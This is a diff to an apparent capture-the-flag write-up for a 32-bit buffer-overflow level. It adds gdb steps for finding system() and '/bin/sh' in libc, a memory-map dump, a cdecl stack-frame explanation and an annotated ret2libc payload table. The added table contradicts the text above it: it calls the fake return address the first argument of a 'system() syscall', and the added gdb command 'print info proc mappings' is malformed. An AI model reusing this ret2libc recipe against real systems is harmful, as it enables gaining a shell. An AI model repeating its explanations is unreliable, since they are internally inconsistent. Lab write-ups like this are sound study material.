@@ -159,6 +159,19 @@ This gadget acts as a trampoline that redirects execution after the validation c
 
 The address of the `system()` function inside `libc` must be identified.
 
+With `gdb` we need to run
+
+```bash
+gdb ./level2
+```
+
+and inside the debugger
+
+```bash
+ start
+ print system
+```
+
 Address used:
 
 ```text
@@ -172,6 +185,48 @@ This function will execute shell commands.
 ## Step 4 – Locate the `"/bin/sh"` String
 
 A valid pointer to the `"/bin/sh"` string must be supplied as the first argument to `system()`.
+
+To find address of such a string we will do blanket search over all included librarys.
+
+To display all included librarys at runtime:
+
+```bash
+gdb ./level2
+```
+
+and inside the debugger
+
+```bash
+ start
+ print info proc mappings
+```
+
+This returns something similar to:
+```bash
+process 5919
+Mapped address spaces:
+
+	Start Addr   End Addr       Size     Offset objfile
+	 0x8048000  0x8049000     0x1000        0x0 /home/user/level2/level2
+	 0x8049000  0x804a000     0x1000        0x0 /home/user/level2/level2
+	0xb7e2b000 0xb7e2c000     0x1000        0x0 
+	0xb7e2c000 0xb7fcf000   0x1a3000        0x0 /lib/i386-linux-gnu/libc-2.15.so
+	0xb7fcf000 0xb7fd1000     0x2000   0x1a3000 /lib/i386-linux-gnu/libc-2.15.so
+	0xb7fd1000 0xb7fd2000     0x1000   0x1a5000 /lib/i386-linux-gnu/libc-2.15.so
+	0xb7fd2000 0xb7fd5000     0x3000        0x0 
+	0xb7fdb000 0xb7fdd000     0x2000        0x0 
+	0xb7fdd000 0xb7fde000     0x1000        0x0 [vdso]
+	0xb7fde000 0xb7ffe000    0x20000        0x0 /lib/i386-linux-gnu/ld-2.15.so
+	0xb7ffe000 0xb7fff000     0x1000    0x1f000 /lib/i386-linux-gnu/ld-2.15.so
+	0xb7fff000 0xb8000000     0x1000    0x20000 /lib/i386-linux-gnu/ld-2.15.so
+	0xbffdf000 0xc0000000    0x21000        0x0 [stack]
+```
+
+To scan all libraries globally, start at the lowest library address `(0xb7e2c000)` and define a search range of `2000000 bytes` to ensure full coverage
+
+```bash
+  find 0xb7e2c000, +2000000, "/bin/sh"
+```
 
 Address used:
 
@@ -197,15 +252,25 @@ Because the binary is compiled for the `elf32-i386` architecture, all memory add
 
 The exploit payload must be carefully aligned so that execution flow continues correctly after the ROP gadget executes.
 
+In older 32-bit environments, the cdecl calling convention is used. Parameters are passed entirely on the stack rather than in registers.
+
+To redirect control flow directly to system() in a 32-bit environment, the stack must manually replicate a standard cdecl call frame. Upon entry, the stack pointer (ESP) must point to a precise sequence of 4-byte values:
+
+* ESP + 0 (Return Address): The top of the stack must contain a 4-byte return address. Because system() assumes it was invoked via a call instruction, it expects this value to be the location where execution resumes after completion. Providing an invalid pointer here will cause a crash upon function exit.
+
+* ESP + 4 (Command Pointer): Directly above the return address sits the primary argument. This must be a valid memory address referencing a null-terminated ASCII string (such as "/bin/sh") that defines the command for the shell to execute.
+
+Correctly structuring this layout ensures the function resolves its parameter without corrupting the execution state.
+
 Payload structure:
 
 | Offset | Content | Description |
 |---|---|---|
-| `0 - 79` | `"A" * 80` | Buffer padding |
-| `80 - 83` | `0x0804853e` | Overwritten EIP (`ret` gadget) |
-| `84 - 87` | `0xb7e6b060` | Address of `system()` |
-| `88 - 91` | `"JUNK"` | Fake return address |
-| `92 - 95` | `0xb7f8cc58` | Pointer to `"/bin/sh"` |
+| `0 - 79` | `"A" * 80` | Buffer padding. Overwrites buffer and EBP |
+| `80 - 83` | `0x0804853e` | Overwritten EIP (`ret` gadget), To this address execution jump after ovrload |
+| `84 - 87` | `0xb7e6b060` | Address of `system()`, To this address execution jumps after `ret` gadget |
+| `88 - 91` | `"JUNK"` | Fake return address, This is the first argument for `system()` syscall. Value here is not important size needs to be 4 bytes(32 bit os) |
+| `92 - 95` | `0xb7f8cc58` | Pointer to `"/bin/sh"`, This is the second argument for `system()` syscall |
 
 ---
 
